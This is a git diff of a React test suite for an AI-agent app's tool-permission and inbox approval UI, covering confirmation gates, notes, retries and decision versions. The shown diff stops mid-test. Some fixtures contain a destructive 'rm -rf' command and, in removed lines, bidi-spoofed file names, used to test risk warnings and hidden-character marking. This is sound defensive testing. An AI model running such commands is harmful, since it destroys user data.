@@ -1,22 +1,40 @@
-import { readFileSync } from 'node:fs'
-import { cleanup, fireEvent, render } from '@testing-library/react'
+import { act, cleanup, fireEvent, render, renderHook } from '@testing-library/react'
 import { createRef } from 'react'
 import { afterEach, beforeEach, describe, expect, it, onTestFinished, vi } from 'vitest'
 import type { SessionSummary } from '@shared/agent-host'
 import { sessionKey } from '@shared/session-keys'
 import { onHost } from '@renderer/lib/host-paths'
 import { KETTU_ALLOW_SESSION_OPTION_ID } from '@shared/permission-modes'
-import type { BotWorkRequestEntry, PermissionOption, ToolEntry } from '@shared/thread'
+import type {
+  BotWorkRequestEntry,
+  DecisionEntry,
+  PermissionOption,
+  ToolEntry,
+} from '@shared/thread'
+import * as notifications from '@renderer/components/ui/toast'
 import { TooltipProvider } from '@renderer/components/ui/tooltip'
+import { useInboxUiStore } from '@renderer/features/inbox/inbox-store'
+import { EntryRequestBody, RequestCardBody } from '@renderer/features/inbox/request-card'
+import { entryToInboxItem, type InboxEntryItem } from '@renderer/features/inbox/requests-model'
+import * as notes from '@renderer/features/inbox/send-note'
+import { useInboxNote } from '@renderer/features/inbox/use-inbox-note'
 import {
-  HomeBatchDetail,
-  HomeBlockingEntryBody,
-} from '@renderer/features/overview/home-blocking-detail'
-import { entryToInboxItem, type InboxEntryItem } from '@renderer/features/overview/inbox-model'
+  dismissStaleRequest,
+  isCurrentRequest,
+  requestWasReplaced,
+  resetInboxRequestsStore,
+  useClearedInboxSessions,
+  useInboxRequests,
+  useInboxRequestsStore,
+} from '@renderer/features/inbox/use-requests'
+import OverviewPage from '@renderer/features/overview/overview-page'
+import { useOverviewUiStore } from '@renderer/features/overview/overview-store'
 import { pickAllowOption } from '@renderer/features/swarm/use-swarm-approvals'
 import { ANSWER_PAUSE_MS } from '@renderer/lib/answer-pause'
 import { relativePath } from '@renderer/lib/format'
-import { applyLanguage } from '@renderer/lib/i18n'
+import { followRemoteHosts } from '@renderer/lib/host'
+import { applyLanguage, i18n } from '@renderer/lib/i18n'
+import { isMac } from '@renderer/lib/platform'
 import { BotWorkRequestEntry as BotWorkRequestCard } from '@renderer/features/session/entries/bot-work-request-entry'
 import { PermissionEntry } from '@renderer/features/session/entries/permission-card'
 import {
@@ -26,7 +44,7 @@ import {
 import { useSessionsStore } from '@renderer/stores/sessions'
 import { useSettingsStore } from '@renderer/stores/settings'
 import { useThreadsStore } from '@renderer/stores/threads'
-import { useViewStore } from '@renderer/stores/view'
+import { openOverview, useViewStore } from '@renderer/stores/view'
 import { seedStores, settle } from './fixtures'
 
 vi.mock('@renderer/features/session/entries/use-diff-stats', () => ({
@@ -53,9 +71,9 @@ interface RespondParams {
   optionId: string
 }
 
-const COLLAPSED_EXTRA = '.k-ov-extra-content button[aria-expanded="false"]'
-
 let answers: { requestId: string; optionId: string }[]
+const approvalRpc = vi.fn<(method: string, params: unknown) => Promise<unknown>>()
+let decisions: unknown[]
 let answerTargets: { hostId: string | null; sessionId: string | undefined }[]
 let skipped = 0
 const later = (ms: number) => {
@@ -86,6 +104,7 @@ function queryOne<T extends Element>(container: HTMLElement, selector: string): 
 
 function makeToolItem(overrides: {
   id?: string
+  requestId?: string
   toolKind?: ToolEntry['toolKind']
   title?: string
   rawInput?: string
@@ -108,7 +127,7 @@ function makeToolItem(overrides: {
     ...(overrides.rawInput !== undefined ? { rawInput: overrides.rawInput } : {}),
     ...(overrides.commandInput ? { commandInput: overrides.commandInput } : {}),
     permission: {
-      requestId: `req-${id}`,
+      requestId: overrides.requestId ?? `req-${id}`,
       options: overrides.options,
       ...(overrides.risk ? { risk: overrides.risk } : {}),
       ...(overrides.reason ? { reason: overrides.reason } : {}),
@@ -139,6 +158,7 @@ function makeToolItem(overrides: {
       turnStartedAt: 1,
     },
   }
+  useSessionsStore.getState().upsert(summary)
   useThreadsStore.setState({
     replicas: {
       [SESSION]: {
@@ -157,35 +177,70 @@ function makeToolItem(overrides: {
 }
 
 function renderBlocking(item: InboxEntryItem) {
-  const replyRef = createRef<HTMLInputElement | null>()
-  return {
-    replyRef,
-    ...render(
-      <TooltipProvider>
-        <HomeBlockingEntryBody
-          item={item}
-          header={<h2>{item.title}</h2>}
-          replyRef={replyRef}
-          onMarkActed={() => {}}
-          onLater={() => {}}
-        />
-      </TooltipProvider>,
-    ),
-  }
+  return render(
+    <TooltipProvider>
+      <RequestCardBody
+        item={item}
+        ts={i18n.getFixedT('en', 'session')}
+        onAnswered={() => {}}
+        onEnlargeDecision={() => {}}
+        onClose={() => {}}
+      />
+    </TooltipProvider>,
+  )
+}
+
+function renderPermission(item: InboxEntryItem) {
+  return render(
+    <TooltipProvider>
+      <PermissionEntry
+        ref={createRef<HTMLDivElement>()}
+        sessionId={SESSION}
+        entry={item.entry as ToolEntry}
+        projectPath={PROJECT}
+        agentName="Agent"
+        media={[]}
+      />
+    </TooltipProvider>,
+  )
+}
+
+function button(container: HTMLElement, label: string) {
+  return queryAll<HTMLButtonElement>(container, 'button').find((el) =>
+    el.textContent?.startsWith(label),
+  )
+}
+
+function expectSessionOnly(container: HTMLElement) {
+  expect(button(container, 'Allow once')).toBeUndefined()
+  expect(button(container, 'Open session')).toBeDefined()
+  expect(answers).toEqual([])
 }
 
 beforeEach(async () => {
   await applyLanguage('en')
   answers = []
+  approvalRpc.mockReset().mockImplementation(async (method) => {
+    if (method === 'decisions.answer') return { answeredAt: Date.now() }
+    return undefined
+  })
+  decisions = []
   skipped = 0
   const realNow = performance.now.bind(performance)
   vi.spyOn(performance, 'now').mockImplementation(() => realNow() + skipped)
   answerTargets = []
   const request = (method: string, params: RespondParams, hostId: string | null = null) => {
+    if (method === 'decisions.answer') {
+      decisions.push(params)
+      return approvalRpc(method, params)
+    }
+    if (['sessions.queue', 'sessions.steer', 'sessions.sendNow'].includes(method)) {
+      return approvalRpc(method, params)
+    }
     if (method !== 'permissions.respond') return new Promise(() => {})
     answerTargets.push({ hostId, sessionId: params.sessionId })
     answers.push({ requestId: params.requestId, optionId: params.optionId })
-    return Promise.resolve(undefined)
+    return approvalRpc(method, params)
   }
   Object.defineProperty(window, 'kettu', {
     configurable: true,
@@ -213,423 +268,308 @@ beforeEach(async () => {
 
 afterEach(() => {
   cleanup()
+  resetInboxRequestsStore()
   vi.restoreAllMocks()
   useThreadsStore.setState({ replicas: {} })
   Object.defineProperty(window, 'kettu', { value: kettu, configurable: true })
 })
 
-describe('Overview blocking permission primary option rules', () => {
-  it('disables Allow once and hides Always allow on destructive asks', async () => {
-    const item = makeToolItem({
-      id: 'dest-no-once',
-      rawInput: 'rm -rf /tmp/demo',
-      risk: 'destructive',
-      options: [
-        { id: 'always', name: 'Always allow', kind: 'allow_always' },
-        { id: 'deny', name: 'Deny', kind: 'reject_once' },
-      ],
-    })
-    const { container } = renderBlocking(item)
-    await settle()
+function formatReplica(session: SessionSummary, version = 1) {
+  const entry: DecisionEntry = {
+    kind: 'decision',
+    id: 'format',
+    format: 1,
+    version,
+    title: 'Pick a format for ' + session.id,
+    context: 'Storage format',
+    options: ['Text', 'Binary'].map((id) => ({
+      id,
+      label: id,
+      summary: id,
+      // yuyu: Exercise the direct pick, without a next step to confirm.
+      then: '',
+      preview: { kind: 'html' as const, htmlBlob: id },
+    })),
+    compare: 'side',
+    blocking: true,
+    status: 'waiting',
+    answer: null,
+    fallbackMarkdown: 'Pick a format',
+    after: null,
+    at: Date.now(),
+  }
+  return { status: 'ready', state: { order: [entry.id], byId: { [entry.id]: entry }, session } }
+}
 
-    const primary = queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!
-    expect(primary).not.toBeNull()
-    expect(primary.disabled).toBe(true)
-    expect(queryOne(container, '.k-ov-inline-extra')).toBeNull()
-
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([])
+it('keeps overview notes with the decision version shown when they were typed', async () => {
+  vi.spyOn(document, 'hasFocus').mockReturnValue(true)
+  const session = useSessionsStore.getState().byId[SESSION]!
+  const show = (version: number) => {
+    useThreadsStore.setState({ replicas: { [SESSION]: formatReplica(session, version) } as never })
+  }
+  show(1)
+  useOverviewUiStore.getState().resetForTests()
+  onTestFinished(() => {
+    useOverviewUiStore.getState().resetForTests()
+    useInboxUiStore.setState(useInboxUiStore.getInitialState())
   })
-
-  it('disables primary Allow once when only reject_once exists', async () => {
-    const item = makeToolItem({
-      id: 'only-reject',
-      rawInput: 'echo hi',
-      risk: 'safe',
-      options: [{ id: 'deny', name: 'Deny', kind: 'reject_once' }],
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const primary = queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!
-    expect(primary.disabled).toBe(true)
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([])
-  })
-
-  it('disables primary Allow once when only allow_always is offered', async () => {
-    const item = makeToolItem({
-      id: 'only-always',
-      rawInput: 'git status',
-      risk: 'safe',
-      options: [
-        { id: 'always', name: 'Always allow', kind: 'allow_always' },
-        { id: 'deny', name: 'Deny', kind: 'reject_once' },
-      ],
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const primary = queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!
-    expect(primary.disabled).toBe(true)
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([])
-
-    const extraBtn = queryOne<HTMLButtonElement>(container, '.k-ov-inline-extra button')!
-    expect(extraBtn).not.toBeNull()
-    expect(extraBtn.textContent).toContain('Always allow')
-    fireEvent.click(extraBtn)
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-only-always', optionId: 'always' }])
-  })
+  openOverview()
+  const { container } = render(
+    <TooltipProvider>
+      <OverviewPage />
+    </TooltipProvider>,
+  )
+  await settle()
+  fireEvent.click(container.querySelector(`[data-overview-row="session:${SESSION}"]`)!)
+  await settle()
+  const field = () => container.querySelector<HTMLInputElement>('.k-ov-say input')!
+  fireEvent.change(field(), { target: { value: 'First version' } })
+  act(() => show(2))
+  await settle()
+  expect(field().value).toBe('')
+  fireEvent.change(field(), { target: { value: '  Second version  ' } })
+  later(ANSWER_PAUSE_MS + 50)
+  fireEvent.click(queryOne<HTMLButtonElement>(container, '.k-ib-opt')!)
+  await settle()
+  expect(decisions).toMatchObject([{ version: 2, note: 'Second version' }])
 })
 
-describe('Overview blocking permission note Enter guard', () => {
-  const stdOptions: PermissionOption[] = [
+it('pauses an already loaded decision when switching overview sessions', async () => {
+  const now = vi.mocked(performance.now).mockReturnValue(1000)
+  vi.spyOn(document, 'hasFocus').mockReturnValue(true)
+  const waiting = useSessionsStore.getState().byId[SESSION]!
+  const sessions = [waiting, { ...waiting, id: 'second', title: 'Second session' }]
+  useSessionsStore.getState().setAll(sessions)
+  useThreadsStore.setState({
+    replicas: Object.fromEntries(sessions.map((s) => [s.id, formatReplica(s)])) as never,
+  })
+  useOverviewUiStore.getState().resetForTests()
+  onTestFinished(() => useOverviewUiStore.getState().resetForTests())
+  openOverview()
+  const { container } = render(
+    <TooltipProvider>
+      <OverviewPage />
+    </TooltipProvider>,
+  )
+  await settle()
+  const select = async (id: string) => {
+    fireEvent.click(container.querySelector(`[data-overview-row="session:${id}"]`)!)
+    await settle()
+    expect(container.textContent).toContain('Pick a format for ' + id)
+  }
+  await select(SESSION)
+  now.mockReturnValue(2000)
+  await select('second')
+  const pick = queryOne<HTMLButtonElement>(container, '.k-ib-opt')!
+  pick.focus()
+  now.mockReturnValue(2000 + ANSWER_PAUSE_MS - 1)
+  fireEvent.keyDown(pick, { key: '1' })
+  fireEvent.click(pick)
+  await settle()
+  expect(decisions).toEqual([])
+  now.mockReturnValue(2000 + ANSWER_PAUSE_MS)
+  fireEvent.click(pick)
+  await settle()
+  expect(decisions).toEqual([
+    { sessionId: 'second', entryId: 'format', version: 1, optionId: 'Text', kind: 'pick' },
+  ])
+})
+
+describe('Inbox answers and notes', () => {
+  const options: PermissionOption[] = [
     { id: 'once', name: 'Allow once', kind: 'allow_once' },
     { id: 'deny', name: 'Deny', kind: 'reject_once' },
   ]
 
-  it('ignores bare Enter and accepts Cmd+Enter on destructive note', async () => {
-    const item = makeToolItem({
-      id: 'dest-enter',
-      rawInput: 'rm -rf /tmp/demo',
-      risk: 'destructive',
-      options: stdOptions,
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const input = queryOne<HTMLInputElement>(container, '.k-ov-note-input')!
-    expect(input).not.toBeNull()
-
-    fireEvent.keyDown(input, { key: 'Enter' })
-    await settle()
-    expect(answers).toEqual([])
-
-    fireEvent.keyDown(input, { key: 'Enter', metaKey: true })
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-dest-enter', optionId: 'once' }])
-  })
-
-  it('accepts Ctrl+Enter in the note field for destructive requests', async () => {
-    const item = makeToolItem({
-      id: 'dest-ctrl-enter',
-      rawInput: 'rm -rf /tmp/demo',
-      risk: 'destructive',
-      options: stdOptions,
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const input = queryOne<HTMLInputElement>(container, '.k-ov-note-input')!
-    fireEvent.keyDown(input, { key: 'Enter', ctrlKey: true })
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-dest-ctrl-enter', optionId: 'once' }])
-  })
-
-  it('still allows bare Enter in the note field for safe requests', async () => {
-    const item = makeToolItem({
-      id: 'safe-enter',
-      rawInput: 'git status',
-      risk: 'safe',
-      options: stdOptions,
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const input = queryOne<HTMLInputElement>(container, '.k-ov-note-input')!
-    fireEvent.keyDown(input, { key: 'Enter' })
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-safe-enter', optionId: 'once' }])
-  })
-})
-
-describe('Overview review-before-allow fold gate and 64 KiB truncation', () => {
-  const stdOptions: PermissionOption[] = [
-    { id: 'once', name: 'Allow once', kind: 'allow_once' },
-    { id: 'always', name: 'Always allow', kind: 'allow_always' },
-    { id: 'deny', name: 'Deny', kind: 'reject_once' },
-  ]
-
-  it('expands hidden file paths on first Allow click and approves on second', async () => {
-    const item = makeToolItem({
-      id: 'five-files',
+  function showApproval(requestId: string, choices = options) {
+    return makeToolItem({
+      id: 'read-export',
+      requestId,
       toolKind: 'read',
-      title: 'Read files',
-      locations: [
-        { path: `${PROJECT}/a.ts` },
-        { path: `${PROJECT}/b.ts` },
-        { path: `${PROJECT}/c.ts` },
-        { path: `${PROJECT}/d.ts` },
-        { path: `${PROJECT}/e.ts` },
-      ],
+      title: 'Read /shared/accounts.csv',
+      options: choices,
       risk: 'safe',
-      options: stdOptions,
     })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const primary = queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!
-    const toggle = queryOne<HTMLButtonElement>(container, '.k-ov-fact-toggle')!
-    expect(toggle.getAttribute('aria-expanded')).toBe('false')
-    expect(toggle.textContent).toContain('2')
-
-    // First click expands hidden paths and does not send RPC.
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([])
-    const expandedToggle = queryOne<HTMLButtonElement>(container, '.k-ov-fact-toggle')!
-    expect(expandedToggle.getAttribute('aria-expanded')).toBe('true')
-    const factItems = queryAll(container, '.k-ov-fact-list li').map((el) => el.textContent)
-    expect(factItems).toEqual(['a.ts', 'b.ts', 'c.ts', 'd.ts', 'e.ts'])
-
-    // Immediate click within the post-expand pause does not approve yet.
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([])
-
-    // Second click after the post-expand pause approves.
-    later(ANSWER_PAUSE_MS + 50)
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-five-files', optionId: 'once' }])
-  })
-
-  it('allows Deny immediately even while file paths are still folded', async () => {
-    const item = makeToolItem({
-      id: 'deny-folded',
-      toolKind: 'read',
-      title: 'Read files',
-      locations: [
-        { path: `${PROJECT}/a.ts` },
-        { path: `${PROJECT}/b.ts` },
-        { path: `${PROJECT}/c.ts` },
-        { path: `${PROJECT}/d.ts` },
-      ],
-      risk: 'safe',
-      options: stdOptions,
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const deny = queryOne<HTMLButtonElement>(container, '[data-ov-secondary]')!
-    fireEvent.click(deny)
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-deny-folded', optionId: 'deny' }])
-  })
-
-  function mockTallClamp(height = 700) {
-    vi.spyOn(HTMLElement.prototype, 'getBoundingClientRect').mockReturnValue(
-      new DOMRect(0, 0, 500, 400),
-    )
-    vi.spyOn(HTMLElement.prototype, 'scrollHeight', 'get').mockReturnValue(height)
-    class MockResizeObserver {
-      private cb: ResizeObserverCallback
-      private active = true
-      constructor(cb: ResizeObserverCallback) {
-        this.cb = cb
-      }
-      observe(target: Element) {
-        queueMicrotask(() => {
-          if (!this.active || !target.isConnected) return
-          const box = [{ blockSize: height, inlineSize: 500 }]
-          const entry = {
-            target,
-            contentRect: new DOMRect(0, 0, 500, height),
-            borderBoxSize: box,
-            contentBoxSize: box,
-            devicePixelContentBoxSize: box,
-          } as unknown as ResizeObserverEntry
-          this.cb([entry], this)
-        })
-      }
-      unobserve() {}
-      disconnect() {
-        this.active = false
-      }
-    }
-    vi.spyOn(globalThis, 'ResizeObserver').mockImplementation(MockResizeObserver)
   }
 
-  it('does not block Allow on a folded in-project diff when paths are shown', async () => {
-    mockTallClamp(700)
-    const item = makeToolItem({
-      id: 'proj-diff',
-      toolKind: 'edit',
-      title: 'Edit app.ts',
-      locations: [{ path: `${PROJECT}/src/app.ts` }],
-      content: [
-        {
-          type: 'diff',
-          path: `${PROJECT}/src/app.ts`,
-          oldText: Array.from({ length: 80 }, (_, i) => `old ${i}`).join('\n'),
-          newText: Array.from({ length: 80 }, (_, i) => `new ${i}`).join('\n'),
-        },
-      ],
-      risk: 'safe',
-      options: stdOptions,
+  async function openWaitingInbox() {
+    vi.spyOn(document, 'hasFocus').mockReturnValue(true)
+    useSessionsStore.getState().setAll([useSessionsStore.getState().byId[SESSION]!])
+    useOverviewUiStore.getState().resetForTests()
+    onTestFinished(() => {
+      useOverviewUiStore.getState().resetForTests()
+      useInboxUiStore.setState(useInboxUiStore.getInitialState())
     })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    // In-project diff stays folded, yet Allow still proceeds on the first click.
-    expect(queryOne<HTMLButtonElement>(container, COLLAPSED_EXTRA)).not.toBeNull()
-    const primary = queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-proj-diff', optionId: 'once' }])
-  })
-
-  it('expands clamped markdown block on first Allow click and approves next', async () => {
-    mockTallClamp(700)
-    const item = makeToolItem({
-      id: 'clamped-md',
-      toolKind: 'other',
-      title: 'mcp__postgres__query',
-      content: [
-        {
-          type: 'markdown',
-          markdown: Array.from({ length: 40 }, (_, i) => `Line ${i}: SELECT ${i}`).join('\n'),
-        },
-      ],
-      risk: 'safe',
-      options: stdOptions,
+    openOverview()
+    useOverviewUiStore.getState().setTab('inbox')
+    useInboxUiStore.getState().selectInboxItem('session:' + SESSION, {
+      showAllClear: false,
+      narrowOpen: true,
     })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const collapsedBtn = queryOne<HTMLButtonElement>(container, COLLAPSED_EXTRA)
-    expect(collapsedBtn).not.toBeNull()
-
-    const primary = queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([])
-    expect(queryOne<HTMLButtonElement>(container, COLLAPSED_EXTRA)).toBeNull()
-
-    later(ANSWER_PAUSE_MS + 50)
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-clamped-md', optionId: 'once' }])
-  })
-
-  it('flags 64 KiB truncated rawInput, hides Always allow, and permits Allow once', async () => {
-    const item = makeToolItem({
-      id: 'trunc-input',
-      toolKind: 'other',
-      title: 'mcp__db__query',
-      rawInput: '{"sql":"SELECT 1"}\n…',
-      risk: 'safe',
-      options: stdOptions,
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const warn = queryOne(container, '.k-ov-callout-warn')
-    expect(warn?.textContent).toContain('only the beginning is shown')
-    expect(queryOne(container, '.k-ov-inline-extra')).toBeNull()
-
-    const primary = queryOne<HTMLButtonElement>(container, '[data-ov-primary]')!
-    expect(primary.disabled).toBe(false)
-    fireEvent.click(primary)
-    await settle()
-    expect(answers).toEqual([{ requestId: 'req-trunc-input', optionId: 'once' }])
-  })
-})
-
-describe('Overview session-allow Full access disclosure and reserved option kind guard', () => {
-  it('states Full access switch directly on the session-allow button', async () => {
-    const item = makeToolItem({
-      id: 'sess-full',
-      rawInput: 'git status',
-      risk: 'safe',
-      options: [
-        { id: 'once', name: 'Allow once', kind: 'allow_once' },
-        {
-          id: KETTU_ALLOW_SESSION_OPTION_ID,
-          name: 'Always allow in this session',
-          kind: 'allow_always',
-          description: 'Switch this session to Full access',
-        },
-        { id: 'deny', name: 'Deny', kind: 'reject_once' },
-      ],
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    const extraBtn = queryOne<HTMLButtonElement>(container, '.k-ov-inline-extra button')!
-    expect(extraBtn).not.toBeNull()
-    expect(extraBtn.textContent).toContain('Full access')
-    expect(extraBtn.hasAttribute('data-danger')).toBe(true)
-  })
-
-  it('ignores reserved session option id when option.kind is not allow_always', async () => {
-    const item = makeToolItem({
-      id: 'forged-id',
-      rawInput: 'git status',
-      risk: 'safe',
-      options: [
-        { id: 'once', name: 'Allow once', kind: 'allow_once' },
-        { id: KETTU_ALLOW_SESSION_OPTION_ID, name: 'Spoofed reject', kind: 'reject_once' },
-      ],
-    })
-    const { container } = renderBlocking(item)
-    await settle()
-
-    expect(queryOne(container, '.k-ov-inline-extra')).toBeNull()
-  })
-})
-
-describe('Hidden and bidi characters are explicitly marked in Overview', () => {
-  it('marks RLO and ZWSP in commands, paths, and batch rows', async () => {
-    const cmdItem = makeToolItem({
-      id: 'hidden-cmd',
-      rawInput: 'echo \u202Egpj.exe && echo \u200Btail',
-      risk: 'risky',
-      options: [
-        { id: 'once', name: 'Allow once', kind: 'allow_once' },
-        { id: 'deny', name: 'Deny', kind: 'reject_once' },
-      ],
-    })
-    const { container, unmount } = renderBlocking(cmdItem)
-    await settle()
-
-    const cmdText = queryOne(container, '.k-ov-cmd pre')?.textContent ?? ''
-    expect(cmdText).toContain('[U+202E]')
-    expect(cmdText).toContain('[U+200B]')
-    unmount()
-
-    const pathItem = makeToolItem({
-      id: 'hidden-path',
-      toolKind: 'read',
-      title: 'Read file',
-      locations: [{ path: `${PROJECT}/src/\u202Eevil.ts` }],
-      risk: 'safe',
-      options: [
-        { id: 'once', name: 'Allow once', kind: 'allow_once' },
-        { id: 'deny', name: 'Deny', kind: 'reject_once' },
-      ],
-    })
-    const batchView = render(
+    const { container } = render(
       <TooltipProvider>
-        <HomeBatchDetail
-          picked={[pathItem]}
-          allBlocking={[pathItem]}
-          busy={false}
-          error={null}
-          onRemove={() => {}}
-          onClear={() => {}}
-          onRespond={() => {}}
-        />
+        <OverviewPage />
       </TooltipProvider>,
     )
     await settle()
-    const batchText = queryOne(batchView.container, '.k-ov-batch-item code')?.textContent ?? ''
-    expect(batchText).toContain('[U+202E]')
+    later(ANSWER_PAUSE_MS + 50)
+    return {
+      container,
+      note: () => container.querySelector<HTMLInputElement>('.k-ib-reply__input')!,
+      answer: (label: string) => fireEvent.click(button(container, label)!),
+      pick: () => fireEvent.click(queryOne<HTMLButtonElement>(container, '.k-ib-opt')!),
+    }
+  }
+
+  it.each(['safe', 'destructive'] as const)(
+    'keeps Enter in the note separate from a %s approval',
+    async (risk) => {
+      makeToolItem({ risk, rawInput: risk === 'safe' ? 'git status' : 'rm -rf /tmp/demo', options })
+      const { note, container, answer } = await openWaitingInbox()
+      const modEnter = { key: 'Enter', metaKey: isMac, ctrlKey: !isMac, composed: true }
+      if (risk === 'destructive') {
+        expect(button(container, 'Allow once')).toBeUndefined()
+        answer('Show full request')
+        await settle()
+        later(ANSWER_PAUSE_MS + 50)
+      }
+      note().focus()
+      fireEvent.keyDown(note(), { key: 'Enter' })
+      fireEvent.keyDown(note(), modEnter)
+      await settle()
+      expect(answers).toEqual([])
+      const allow = button(container, 'Allow once')!
+      allow.focus()
+      if (risk === 'destructive') {
+        expect(fireEvent.keyDown(allow, { key: 'Enter', composed: true })).toBe(false)
+        fireEvent.keyDown(allow, { ...modEnter, repeat: true })
+        expect(answers).toEqual([])
+        fireEvent.keyDown(allow, modEnter)
+      } else {
+        expect(fireEvent.keyDown(allow, { key: 'Enter', composed: true })).toBe(true)
+        fireEvent.click(allow, { detail: 0 })
+      }
+      await settle()
+      expect(answers).toEqual([{ requestId: 'req-tool-1', optionId: 'once' }])
+    },
+  )
+
+  it('allows a revised decision while the earlier version is still sending', async () => {
+    const first = Promise.withResolvers<{ answeredAt: number }>()
+    approvalRpc.mockReturnValueOnce(first.promise)
+    const show = (version: number) => {
+      const replica = formatReplica(useSessionsStore.getState().byId[SESSION]!, version)
+      useThreadsStore.setState({ replicas: { [SESSION]: replica } as never })
+    }
+    show(1)
+    const { pick } = await openWaitingInbox()
+    pick()
+    expect(decisions).toMatchObject([{ version: 1 }])
+    act(() => show(2))
+    await settle()
+    later(ANSWER_PAUSE_MS + 50)
+    pick()
+    await act(async () => first.resolve({ answeredAt: Date.now() }))
+    expect(decisions).toMatchObject([{ version: 1 }, { version: 2 }])
+  })
+
+  it('accepts a replacement approval and preserves the next note across late receipts', async () => {
+    const first = Promise.withResolvers<void>()
+    const second = Promise.withResolvers<void>()
+    approvalRpc.mockReturnValueOnce(first.promise).mockReturnValueOnce(second.promise)
+    showApproval('first')
+    const { answer, note } = await openWaitingInbox()
+    answer('Allow once')
+    expect(answers).toEqual([{ requestId: 'first', optionId: 'once' }])
+    act(() => {
+      showApproval('second')
+    })
+    await settle()
+    later(ANSWER_PAUSE_MS + 50)
+    answer('Deny')
+    expect.soft(answers).toEqual([
+      { requestId: 'first', optionId: 'once' },
+      { requestId: 'second', optionId: 'deny' },
+    ])
+    act(() => {
+      showApproval('third')
+    })
+    await settle()
+    fireEvent.change(note(), { target: { value: 'Keep this note' } })
+    await act(async () => second.resolve())
+    await act(async () => first.resolve())
+    expect(note().value).toBe('Keep this note')
+    expect(useInboxUiStore.getState().allClearShown).toBe(false)
+  })
+
+  it.each([
+    ['Allow once', 'once', 'sessions.steer'],
+    ['Deny', 'deny', 'sessions.sendNow'],
+  ])('retries only the queued note after %s succeeds', async (label, optionId, method) => {
+    const toast = vi.spyOn(notifications, 'toast').mockImplementation(() => {})
+    approvalRpc
+      .mockResolvedValueOnce(undefined)
+      .mockResolvedValueOnce({ itemId: 'queued' })
+      .mockRejectedValueOnce(new Error('Disconnected'))
+    showApproval('with-note')
+    const { answer, note } = await openWaitingInbox()
+    fireEvent.change(note(), { target: { value: '  Try another folder  ' } })
+    answer(label)
+    await settle()
+    const queued = { sessionId: SESSION, itemId: 'queued' }
+    const content = [{ type: 'text', text: 'Try another folder' }]
+    expect(approvalRpc.mock.calls).toMatchObject([
+      ['permissions.respond', { requestId: 'with-note', optionId }],
+      ['sessions.queue', { sessionId: SESSION, content }],
+      [method, queued],
+    ])
+    const retry = toast.mock.calls.find(([, , opts]) => opts?.duration === Infinity)?.[1]
+    expect(retry).toBeDefined()
+    retry!.onClick(document.createElement('button'))
+    await settle()
+    expect(approvalRpc.mock.calls.slice(3)).toEqual([[method, queued]])
+  })
+
+  it('retains a native rejection note until the answer succeeds', async () => {
+    vi.spyOn(notifications, 'toast').mockImplementation(() => {})
+    approvalRpc.mockRejectedValueOnce(new Error('Disconnected'))
+    const item = showApproval('reject-note', [options[0]!, { ...options[1]!, note: true }])
+    const { answer, note } = await openWaitingInbox()
+    const { result } = renderHook(() => useInboxNote(item.summary, item))
+    fireEvent.change(note(), { target: { value: '  Use the local copy  ' } })
+    answer('Deny')
+    await settle()
+    expect(note().value).toBe('  Use the local copy  ')
+    answer('Deny')
+    await settle()
+    const params = { requestId: 'reject-note', optionId: 'deny', note: 'Use the local copy' }
+    expect(approvalRpc.mock.calls).toMatchObject([
+      ['permissions.respond', params],
+      ['permissions.respond', params],
+    ])
+    expect(result.current.draft).toBe('')
+  })
+
+  it('preserves a new edit with identical text when a note receipt arrives', async () => {
+    const item = showApproval('rewrite')
+    const receipt = Promise.withResolvers<void>()
+    vi.spyOn(notes, 'sendInboxNote').mockReturnValue(receipt.promise)
+    const { result } = renderHook(() => useInboxNote(item.summary, item))
+    act(() => result.current.setDraft('Use the local copy'))
+    let pending!: Promise<void>
+    act(() => {
+      pending = result.current.send()
+    })
+    act(() => {
+      result.current.setDraft('')
+      result.current.setDraft('Use the local copy')
+    })
+    await act(async () => {
+      receipt.resolve()
+      await pending
+    })
+    expect(result.current.draft).toBe('Use the local copy')
+    act(() => result.current.setDraft(''))
   })
 })
 
@@ -646,26 +586,393 @@ describe('Overview and session permission cards expose unshown rawInput before A
   }
 
   it.each([
+    ['en', "Don't ask again for read-only actions in this step"],
+    ['zh-CN', '这一步里只看不改的不再问'],
+  ] as const)('labels read-only step approvals in %s', async (lang, label) => {
+    await applyLanguage(lang)
+    const item = makeToolItem({
+      rawInput: 'git status',
+      risk: 'safe',
+      options: [
+        ...stdOptions,
+        {
+          id: '__kettu_allow_read_only__',
+          name: 'Host fallback',
+          kind: 'allow_always',
+          nameTemplate: { key: 'permission.allowReadOnly' },
+        },
+      ],
+    })
+    const { container } = renderBlocking(item)
+    await settle()
+    expect(allText(container)).toContain(label)
+    expect(button(container, label)).toBeUndefined()
+  })
+
+  it('states the Full access switch but leaves lasting grants to the session', async () => {
+    const item = makeToolItem({
+      rawInput: 'git status',
+      risk: 'safe',
+      options: [
